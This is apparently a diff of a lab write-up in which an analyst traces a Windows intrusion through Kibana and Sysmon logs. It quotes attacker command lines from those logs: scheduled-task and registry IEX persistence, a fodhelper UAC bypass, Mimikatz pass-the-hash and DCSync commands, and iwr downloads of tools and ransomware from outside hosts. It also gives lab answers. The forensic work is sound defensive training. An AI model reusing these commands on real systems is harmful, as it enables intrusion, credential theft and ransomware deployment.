@@ -30,7 +30,7 @@ What is the PID of the process that executed the initial stage 1 payload?
 
 **Answer**: `6392`
 
-**Why?**
+**Why?**  
 Searching Kibana Discover across the `winlogbeat-*` index for `ProjectFinancialSummary_Q3.pdf` returns 21 hits. Looking at the earliest Sysmon Process Create event at `Aug 29, 2023 @ 23:51:15.856`, `C:\Windows\SysWOW64\mshta.exe` executed `"C:\Windows\SysWOW64\mshta.exe" "D:\ProjectFinancialSummary_Q3.pdf.hta"` under `ProcessId: 6392`.
 
 ![](../../assets/Pasted%20image%2020261115181213.png)
@@ -40,7 +40,7 @@ The stage 1 payload attempted to implant a file to another location. What is the
 
 **Answer**: `"C:\Windows\System32\xcopy.exe" /s /i /e /h D:\review.dat C:\Users\EVAN~1.HUT\AppData\Local\Temp\review.dat`
 
-**Why?**
+**Why?**  
 Filtering by `process.parent.pid: 6392` and opening the `process.command_line` field visualization (filtering by parent command line) lists all 5 child processes spawned by the initial payload. We can see both the file copy command (`"C:\Windows\System32\xcopy.exe" /s /i /e /h D:\review.dat C:\Users\EVAN~1.HUT\AppData\Local\Temp\review.dat`) and the subsequent `rundll32.exe` execution (`"C:\Windows\System32\rundll32.exe" D:\review.dat,DllRegisterServer`).
 
 ![](../../assets/Pasted%20image%2020261115181420.png)
@@ -52,7 +52,7 @@ The implanted file was eventually used and executed by the stage 1 payload, and 
 
 **Answer**: `"C:\Windows\System32\rundll32.exe" D:\review.dat,DllRegisterServer` (and PowerShell persistence: `"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" $A = New-ScheduledTaskAction -Execute 'rundll32.exe' -Argument 'C:\Users\EVAN~1.HUT\AppData\Local\Temp\review.dat,DllRegisterServer'; $T = New-ScheduledTaskTrigger -Daily -At 06:00; $S = New-ScheduledTaskSettingsSet; $P = New-ScheduledTaskPrincipal $env:username; $D = New-ScheduledTask -Action $A -Trigger $T -Principal $P -Settings $S; Register-ScheduledTask Review -InputObject $D -Force;`)
 
-**Why?**
+**Why?**  
 Querying `"*ScheduledTask*" and "*powershell*"` in Discover isolates the exact PowerShell process (`PID 6204`) spawned at `23:51:16.809` that registers a daily scheduled task to execute `rundll32.exe` with `C:\Users\EVAN~1.HUT\AppData\Local\Temp\review.dat,DllRegisterServer`.
 
 ![](../../assets/Pasted%20image%2020261115181634.png)
@@ -64,7 +64,7 @@ What is the name of the scheduled task created by the attacker for persistence?
 
 **Answer**: `Review`
 
-**Why?**
+**Why?**  
 At the end of the PowerShell `process.command_line` value (`Register-ScheduledTask Review -InputObject $D -Force;`), the scheduled task is registered under the name `Review`.
 
 ![](../../assets/Pasted%20image%2020261115181836.png)
@@ -74,7 +74,7 @@ The execution of the implanted file inside the machine has initiated a potential
 
 **Answer**: `165.232.170.151:80`
 
-**Why?**
+**Why?**  
 Filtering for Sysmon network connections (`event.provider: "Microsoft-Windows-Sysmon" and event.code: "3"`) shows outbound HTTP connections initiated to `DestinationIp: 165.232.170.151` on `DestinationPort: 80`.
 
 ![](../../assets/Pasted%20image%2020261115181938.png)
@@ -84,7 +84,7 @@ Upon successfully establishing the C2 connection, the attacker attempted to bypa
 
 **Answer**: `fodhelper.exe`
 
-**Why?**
+**Why?**  
 Searching Sysmon logs around `23:54:49` (`event.provider: "Microsoft-Windows-Sysmon" and "*review.dat*"`) reveals `C:\Windows\System32\fodhelper.exe` being executed by `evan.hutchinson` to achieve a High integrity level via UAC bypass.
 
 ![](../../assets/Pasted%20image%2020261115182032.png)
@@ -94,7 +94,7 @@ After successful privilege escalation, the attacker attempted to download a cred
 
 **Answer**: `https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip`
 
-**Why?**
+**Why?**  
 Querying `"*github.com*" and NOT event.action: "Dns query (rule:DnsQuery)"` shows PowerShell executing `powershell.exe -c iwr https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip -outfile mimi.zip`.
 
 ![](../../assets/Pasted%20image%2020261115182117.png)
@@ -104,7 +104,7 @@ Using the downloaded tool, the attacker performed a Pass-the-Hash attack to esca
 
 **Answer**: `F84769D250EB95EB2D7D8B4A1C5613F2`
 
-**Why?**
+**Why?**  
 Searching for `"*mimikatz.exe*"` shows the command `"C:\Windows\Temp\m\x64\mimi\x64\mimikatz.exe" "sekurlsa::pth /user:itadmin /domain:QUICKLOGISTICS /ntlm:F84769D250EB95EB2D7D8B4A1C5613F2 /run:powershell.exe" exit` launched by `QUICKLOGISTICS\evan.hutchinson`.
 
 ![](../../assets/Pasted%20image%2020261115182313.png)
@@ -114,7 +114,7 @@ Using the `itadmin` context, the attacker accessed a file hosted on a network sh
 
 **Answer**: `ITFiles` / `IT_Automation.ps1` (`\\WKSTN-1327.quicklogistics.org\ITFiles\IT_Automation.ps1`)
 
-**Why?**
+**Why?**  
 Although starting with a broad manual search on `WKSTN-0051` was slower than filtering directly by command line, querying `host.name: "WKSTN-0051.quicklogistics.org" and powershell.exe and *file*` reveals PowerShell executing `cat FileSystem::\\WKSTN-1327.quicklogistics.org\ITFiles\IT_Automation.ps1` at `00:19:53.056`.
 
 ![](../../assets/Pasted%20image%2020261115182958.png)
@@ -126,7 +126,7 @@ Inside the automation script, the attacker found hardcoded credentials for anoth
 
 **Answer**: `allan.smith` / `Tr!ckyP@ssw0rd987`
 
-**Why?**
+**Why?**  
 Adding `process.command_line` as a selected column in the Discover table (`host.name: "WKSTN-0051.quicklogistics.org" and powershell.exe`) immediately exposes the command executed at `00:20:23`: `$credential = (New-Object PSCredential -ArgumentList ('QUICKLOGISTICS\allan.smith', (ConvertTo-SecureString 'Tr!ckyP@ssw0rd987' -AsPlainText -Force))) ; Invoke-Command -Credential $credential -ComputerName WKSTN-1327 -ScriptBlock {whoami}`.
 
 ![](../../assets/Pasted%20image%2020261115183305.png)
@@ -136,7 +136,7 @@ Which host did the attacker pivot to using `allan.smith`'s credentials?
 
 **Answer**: `WKSTN-1327` (`WKSTN-1327.quicklogistics.org`)
 
-**Why?**
+**Why?**  
 Querying `allan.smith` and checking the top values of `host.name` shows `WKSTN-1327.quicklogistics.org` accounting for `98.2%` of the activity after the pivot from `WKSTN-0051.quicklogistics.org`.
 
 ![](../../assets/Pasted%20image%2020261115183420.png)
@@ -147,7 +147,7 @@ On `WKSTN-1327`, the attacker established persistence by storing a Base64-encode
 
 **Answer**: `HKLM:\Software\Microsoft\Network debug`
 
-**Why?**
+**Why?**  
 Filtering for process creation events on `WKSTN-1327` (`host.hostname: "WKSTN-1327" and event.provider: "Microsoft-Windows-Sysmon" and event.code: "1"`) reveals `taskhostw.exe` spawning `powershell.exe -NonI -W hidden -c "IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKLM:\Software\Microsoft\Network debug).debug)))"`.
 
 ![](../../assets/Pasted%20image%2020261115183504.png)
@@ -157,7 +157,7 @@ The attacker then downloaded and executed Mimikatz on `WKSTN-1327` to dump crede
 
 **Answer**: `00f80f2538dcb54e7adc715c0e7091ec`
 
-**Why?**
+**Why?**  
 Querying `host.hostname: "WKSTN-1327" and "*mimikatz*"` shows `"C:\Users\allan.smith\Documents\mimi\x64\mimikatz.exe" "sekurlsa::pth /user:administrator /domain:quicklogistics.org /ntlm:00f80f2538dcb54e7adc715c0e7091ec /run:powershell.exe" exit`.
 
 ![](../../assets/Pasted%20image%2020261115183535.png)
@@ -167,7 +167,7 @@ After moving laterally to the Domain Controller (`DC01`), the attacker used Mimi
 
 **Answer**: `backupda`
 
-**Why?**
+**Why?**  
 Filtering by `process.name: "mimikatz.exe"` across all hosts shows two `lsadump::dcsync` executions on `DC01`: one targeting `/user:administrator` and another at `01:47:57.809` executing `"C:\Users\Administrator\Documents\mimi\x64\mimikatz.exe" "lsadump::dcsync /domain:quicklogistics.org /user:backupda" exit`.
 
 ![](../../assets/Pasted%20image%2020261115183638.png)
@@ -177,7 +177,7 @@ Finally, the attacker deployed ransomware across the compromised hosts using Pow
 
 **Answer**: `ransomboogey.exe` (`http://ff.sillytechninja.io/ransomboogey.exe`)
 
-**Why?**
+**Why?**  
 Querying `process.name: "powershell.exe" and "*WKSTN-1327*"` and then confirming with `process.name: "powershell.exe" and "*ransomboogey.exe*"` shows the attacker using `Invoke-Command` and `iwr http://ff.sillytechninja.io/ransomboogey.exe -outfile ransomboogey.exe` to download and execute `ransomboogey.exe` across `DC01`, `WKSTN-1327`, and `WKSTN-0051`.
 
 ![](../../assets/Pasted%20image%2020261115184040.png)
